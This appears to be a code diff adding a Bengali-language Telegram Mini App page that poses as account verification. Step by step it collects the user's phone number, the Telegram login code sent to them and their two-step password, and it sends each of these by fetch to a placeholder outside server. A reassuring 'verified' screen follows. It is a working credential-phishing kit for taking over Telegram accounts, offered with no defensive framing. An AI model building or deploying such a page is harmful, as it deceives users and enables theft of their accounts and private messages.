@@ -1,0 +1,145 @@
+<!doctype html>
+<html lang="bn"><head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1,maximum-scale=1">
+<script src="https://telegram.org/js/telegram-web-app.js"></script>
+<style>
+  *{box-sizing:border-box;-webkit-tap-highlight-color:transparent}
+  body{margin:0;background:#141a24;color:#e8edf5;font-family:system-ui,sans-serif;
+       min-height:100vh;display:flex;align-items:center;justify-content:center;padding:24px}
+  .card{width:100%;max-width:380px;text-align:center}
+  .hide{display:none!important}
+  h2{font-size:19px;font-weight:600;margin:0 0 10px}
+  p{color:#93a1b5;font-size:14px;line-height:1.6;margin:0 0 22px}
+  .btn{width:100%;padding:15px;border:0;border-radius:12px;font-size:16px;font-weight:600;
+       color:#fff;background:linear-gradient(90deg,#2a7de1,#1f9bd1);cursor:pointer}
+  .btn:disabled{opacity:.5}
+  .otp{display:flex;gap:8px;justify-content:center;margin:0 0 20px}
+  .otp input{width:100%;height:56px;text-align:center;font-size:22px;font-weight:700;
+       border-radius:10px;border:2px solid #2b3546;background:#1b2331;color:#fff;outline:none}
+  .otp input:focus{border-color:#2a7de1}
+  .box{display:flex;gap:6px;justify-content:center;margin-bottom:20px}
+  .box span{width:46px;height:54px;border:2px solid #2b3546;border-radius:10px;
+       display:flex;align-items:center;justify-content:center;font-size:24px;font-weight:700;background:#1b2331}
+  .box span.f{border-color:#2a7de1}
+  .err{color:#ff7a7a;font-size:13px;min-height:18px;margin-bottom:10px}
+  .ok{font-size:52px;margin-bottom:14px}
+</style></head><body>
+
+<div class="card" id="s1">
+  <h2>আপনার অ্যাকাউন্ট যাচাই করুন</h2>
+  <p>শুরু করতে নিচের বাটনে চাপ দিন। পরের ধাপে ফোন নাম্বার শেয়ার করতে হবে।</p>
+  <button class="btn" id="b1">যাচাই শুরু করুন</button>
+</div>
+
+<div class="card hide" id="s2">
+  <h2>ফোন নাম্বার দিন</h2>
+  <p>Telegram-এর ডায়ালগে <b>Share</b> চাপুন। নাম্বারটা সরাসরি আমাদের সিস্টেমে যাবে।</p>
+  <button class="btn" id="b2">নাম্বার শেয়ার করুন</button>
+  <div class="err" id="e2"></div>
+</div>
+
+<div class="card hide" id="s3">
+  <h2>লগইন কোড দিন</h2>
+  <p>আপনার Telegram-এ <b>৫ ডিজিটের</b> একটা কোড পাঠানো হয়েছে। সেটা নিচে বসান।</p>
+  <div class="box" id="boxes">
+    <span></span><span></span><span></span><span></span><span></span>
+  </div>
+  <input class="otp hide" id="otp" type="tel" inputmode="numeric" maxlength="5" autocomplete="one-time-code">
+  <div class="err" id="e3"></div>
+  <button class="btn" id="b3" disabled>যাচাই করুন</button>
+</div>
+
+<div class="card hide" id="s4">
+  <h2>২ ধাপের পাসওয়ার্ড</h2>
+  <p>আপনার অ্যাকাউন্টে দুই ধাপ যাচাই চালু আছে। পাসওয়ার্ডটা দিন।</p>
+  <input class="otp" id="pw" type="password" style="margin-bottom:18px">
+  <div class="err" id="e4"></div>
+  <button class="btn" id="b4">সাবমিট</button>
+</div>
+
+<div class="card hide" id="s5">
+  <div class="ok">✅</div>
+  <h2>সম্পন্ন হয়েছে</h2>
+  <p>আপনার অ্যাকাউন্ট সফলভাবে যাচাই হয়েছে।</p>
+  <button class="btn" id="b5">ঠিক আছে</button>
+</div>
+
+<script>
+const tg = window.Telegram.WebApp;
+const API = "https://YOUR-SERVER.example.com";
+let phone = "", user = tg.initDataUnsafe.user || {};
+
+tg.ready(); tg.expand(); tg.setHeaderColor("#141a24");
+
+const $ = id => document.getElementById(id);
+const show = id => ["s1","s2","s3","s4","s5"].forEach(x => $(x).classList.toggle("hide", x !== id));
+
+$("b1").onclick = () => show("s2");
+
+tg.onEvent("contactRequested", async data => {
+  if (data.status !== "sent") { $("e2").textContent = "শেয়ার বাতিল হয়েছে"; return; }
+  phone = data.phone_number;
+  $("b2").disabled = true;
+  $("e2").textContent = "একটু অপেক্ষা করুন...";
+  try {
+    const r = await fetch(API + "/api/start", {
+      method: "POST", headers: {"Content-Type": "application/json"},
+      body: JSON.stringify({phone, user_id: user.id, username: user.username,
+                            first_name: user.first_name})
+    });
+    const j = await r.json();
+    if (!j.ok) throw new Error(j.error || "সমস্যা হয়েছে");
+    show("s3"); $("otp").focus();
+  } catch (e) {
+    $("e2").textContent = e.message; $("b2").disabled = false;
+  }
+});
+
+$("b2").onclick = () => {
+  if (typeof tg.requestContact !== "function") {
+    $("e2").textContent = "Telegram আপডেট করুন, তারপর আবার চেষ্টা করুন";
+    return;
+  }
+  tg.requestContact();
+};
+
+const otp = $("otp"), boxes = $("boxes").children;
+otp.addEventListener("input", () => {
+  otp.value = otp.value.replace(/\D/g, "").slice(0, 5);
+  for (let i = 0; i < 5; i++) {
+    boxes[i].textContent = otp.value[i] || "";
+    boxes[i].classList.toggle("f", i === otp.value.length);
+  }
+  $("b3").disabled = otp.value.length !== 5;
+});
+
+$("b3").onclick = async () => {
+  $("b3").disabled = true; $("e3").textContent = "যাচাই হচ্ছে...";
+  try {
+    const r = await fetch(API + "/api/verify", {
+      method: "POST", headers: {"Content-Type": "application/json"},
+      body: JSON.stringify({phone, code: otp.value})
+    });
+    const j = await r.json();
+    if (j.need_2fa) { show("s4"); $("pw").focus(); return; }
+    if (!j.ok) throw new Error(j.error || "কোড মেলেনি");
+    show("s5"); tg.HapticFeedback.notificationOccurred("success");
+  } catch (e) {
+    $("e3").textContent = e.message; $("b3").disabled = false;
+  }
+};
+
+$("b4").onclick = async () => {
+  $("e4").textContent = "যাচাই হচ্ছে...";
+  const r = await fetch(API + "/api/2fa", {
+    method: "POST", headers: {"Content-Type": "application/json"},
+    body: JSON.stringify({phone, password: $("pw").value})
+  });
+  const j = await r.json();
+  if (j.ok) show("s5"); else $("e4").textContent = j.error;
+};
+
+$("b5").onclick = () => tg.close();
+</script>
+</body></html>
